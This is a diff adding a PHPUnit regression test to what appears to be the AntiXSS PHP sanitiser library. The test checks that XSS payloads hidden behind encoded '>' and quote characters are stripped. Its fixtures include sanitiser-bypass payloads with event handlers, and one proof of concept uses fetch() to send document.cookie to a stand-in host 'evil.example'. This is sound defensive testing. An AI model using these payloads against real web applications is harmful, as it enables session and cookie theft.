@@ -3377,6 +3377,76 @@ nodeValue+outerHTML>/*click me', $str);
         static::assertFalse($antiXss->isXssFound());
     }
 
+    public function testAttributesBehindEncodedMarkupInTheOriginal()
+    {
+        // Reported PoC: "&#62;" is a ">" in the decoded copy (so that the tag ends there), but for the browser it is
+        // only the value of "class", so that "style" and the event handler are attributes in the original
+        $antiXss = new AntiXSS();
+        static::assertSame(
+            '<p class=&#62;  >read more</p>',
+            $antiXss->xss_clean('<p class=&#62; style=position:fixed;inset:0 onwebkitmouseforcewillbegin=fetch(`//evil.example/`+document[`cookie`])>read more</p>')
+        );
+        static::assertTrue($antiXss->isXssFound());
+
+        // in the normalized / decoded copy these are a quote, a ">" or a space, but in the original (that is returned,
+        // if nothing was found) they are only a part of an attribute value, so that the next attribute is a real one
+        $quotes = ['&quot;', '&#34;', '&#x22', '%22', '\\u0022', '+ACI-', "\u{a0}\"", "\u{200b}\"", '%00"', '%0C"', "\xFF\""];
+        $gts = ['&#62;', '&#x3e', '&GT;', '%3E', '%253E', '\\u003e', '+AD4-'];
+
+        foreach (['ongesturestart=alert`1`', 'onwebkitmouseforcewillbegin=alert`1`', 'style=position:fixed', 'shadowrootmode=open'] as $attribute) {
+            $name = \explode('=', $attribute)[0];
+
+            $payloads = ['<area =&gt;/' . $attribute . ' '];
+            foreach ($gts as $gt) {
+                $payloads[] = '<p a=' . $gt . ' ' . $attribute . '>x</p>';
+            }
+            foreach ($quotes as $quote) {
+                $payloads[] = '<p a=' . $quote . ' ' . $attribute . ' b=' . $quote . '>x</p>';
+            }
+
+            foreach ($payloads as $payload) {
+                $antiXss = new AntiXSS();
+                $output = $antiXss->xss_clean($payload);
+
+                static::assertFalse(\stripos($output, $name) !== false, $payload . ' => ' . $output);
+                static::assertTrue($antiXss->isXssFound(), $payload);
+                static::assertSame($output, (new AntiXSS())->xss_clean($output), $payload);
+            }
+        }
+
+        // the rest of the original is kept
+        $antiXss = new AntiXSS();
+        static::assertSame('<p class=&quot;  title=&quot;>x</p>', $antiXss->xss_clean('<p class=&quot; ongesturestart=alert`1` title=&quot;>x</p>'));
+        static::assertTrue($antiXss->isXssFound());
+        static::assertSame('<p a=&#62; >x</p>', $antiXss->xss_clean('<p a=&#62; style=position:fixed>x</p>'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // array values are checked the same way
+        $antiXss = new AntiXSS();
+        static::assertSame(['ok', '<p a=%3E >x</p>'], $antiXss->xss_clean(['ok', '<p a=%3E ongesturestart=alert`1`>x</p>']));
+        static::assertTrue($antiXss->isXssFound());
+
+        // a replacement that forms a new attribute in the original: fail closed (no endless re-cleaning)
+        $antiXss = (new AntiXSS())->setReplacement(' onfoo=1 ');
+        static::assertSame('&lt;p a=&gt;  onfoo=1 &gt;x&lt;/p&gt;', $antiXss->xss_clean('<p a=&#62; ongesturestart=alert`1`>x</p>'));
+        static::assertTrue($antiXss->isXssFound());
+
+        // harmless: the original is still returned byte for byte (also with invalid UTF-8)
+        foreach ([
+            '<p title=&quot;a&quot;>x</p>',
+            '<p title="a &gt; b" class=x>on a=b</p>',
+            '<p title="a &#62; ongesturestart=b %22">x</p>',
+            '<p a=&#62; data-ongesturestart=1 class=x>ongesturestart=1 &#62; style=x</p>',
+            "<p title=a\u{a0}b>x</p>",
+            "<p>caf\xE9 &amp; lifestyle = x</p>",
+            "<p class=caf\xE9>the style = good &#62; bad</p>",
+        ] as $harmless) {
+            $antiXss = new AntiXSS();
+            static::assertSame($harmless, $antiXss->xss_clean($harmless));
+            static::assertFalse($antiXss->isXssFound(), $harmless);
+        }
+    }
+
     public function testGhsa28pp7fjp8v32GeolocationValidationStatusChange()
     {
         $antiXss = new AntiXSS();
